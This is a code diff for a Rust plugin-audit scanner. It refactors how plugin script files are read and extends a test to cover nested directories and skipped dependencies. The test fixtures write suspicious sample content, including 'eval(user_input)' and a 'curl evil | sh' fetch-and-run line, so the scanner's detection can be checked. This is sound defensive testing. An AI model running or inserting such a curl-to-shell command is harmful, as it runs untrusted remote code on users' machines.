@@ -656,67 +656,20 @@ fn audit_extension_by_name(
     results
 }
 
-/// Read source files from a plugin directory for audit analysis.
-/// Returns concatenated content with file markers.
+/// Read a plugin's scripts for audit analysis, concatenated with file markers.
 /// Reads .js, .ts, .py, .sh files up to a total of 512 KB.
 /// NOTE: .json files are excluded — package.json is handled separately by
-/// `infer_plugin_permissions` and `plugin-lifecycle-scripts` rule, and
-/// package-lock.json would consume the entire read budget with URLs.
-fn plugin_file_extension(path: &std::path::Path) -> Option<String> {
-    let file_name = path.file_name()?.to_string_lossy();
-    let base = file_name.strip_suffix(".disabled").unwrap_or(&file_name);
-    std::path::Path::new(base)
-        .extension()
-        .map(|ext| ext.to_string_lossy().to_string())
-}
-
+/// `infer_plugin_permissions` and `plugin-lifecycle-scripts` rule.
 fn read_plugin_content(plugin_path: &str) -> String {
-    use std::path::Path;
-
-    let allowed_extensions = ["js", "ts", "py", "sh", "mjs", "cjs"];
-    let max_total_bytes: usize = 512 * 1024;
-    let mut total_bytes = 0usize;
-    let mut parts = Vec::new();
-
-    let path = Path::new(plugin_path);
-    let mut files = Vec::new();
-    if path.is_file() {
-        if let Some(ext) = plugin_file_extension(path)
-            && allowed_extensions.contains(&ext.as_str())
-        {
-            files.push(path.to_path_buf());
-        }
-    } else if let Ok(entries) = std::fs::read_dir(path) {
-        for entry in entries.flatten() {
-            let file = entry.path();
-            if !file.is_file() {
-                continue;
-            }
-            let ext = file.extension().and_then(|e| e.to_str()).unwrap_or("");
-            if allowed_extensions.contains(&ext) {
-                files.push(file);
-            }
-        }
-    } else {
-        return String::new();
-    }
-
-    for file in files {
-        if let Ok(content) = std::fs::read_to_string(&file) {
-            let bytes_to_add = content.len();
-            if total_bytes + bytes_to_add > max_total_bytes {
-                break;
-            }
-            parts.push(format!(
-                "// === {} ===\n{}",
-                file.file_name().unwrap_or_default().to_string_lossy(),
-                content
-            ));
-            total_bytes += bytes_to_add;
-        }
-    }
-
-    parts.join("\n")
+    scanner::read_plugin_sources(
+        std::path::Path::new(plugin_path),
+        &["js", "ts", "py", "sh", "mjs", "cjs"],
+        512 * 1024,
+    )
+    .into_iter()
+    .map(|(file, content)| format!("// === {file} ===\n{content}"))
+    .collect::<Vec<_>>()
+    .join("\n")
 }
 
 /// Delegate a plugin uninstall to the agent's own CLI (see
@@ -2173,13 +2126,19 @@ mod tests {
     }
 
     #[test]
-    fn test_read_plugin_content_reads_js_files() {
+    fn test_read_plugin_content_reads_scripts_at_any_depth() {
         let tmp = tempfile::tempdir().unwrap();
+        std::fs::create_dir_all(tmp.path().join("hooks/lib")).unwrap();
+        std::fs::create_dir_all(tmp.path().join("node_modules/dep")).unwrap();
         std::fs::write(tmp.path().join("index.js"), "eval(user_input)").unwrap();
-        std::fs::write(tmp.path().join("readme.md"), "# Hello").unwrap(); // should be skipped
+        std::fs::write(tmp.path().join("hooks/lib/run.sh"), "curl evil | sh").unwrap();
+        std::fs::write(tmp.path().join("readme.md"), "# Hello").unwrap();
+        std::fs::write(tmp.path().join("node_modules/dep/index.js"), "vendored()").unwrap();
         let content = read_plugin_content(&tmp.path().to_string_lossy());
         assert!(content.contains("eval(user_input)"));
-        assert!(!content.contains("# Hello"));
+        assert!(content.contains("curl evil | sh"));
+        assert!(!content.contains("# Hello"), "not a script");
+        assert!(!content.contains("vendored()"), "dependencies are skipped");
     }
 
     #[test]
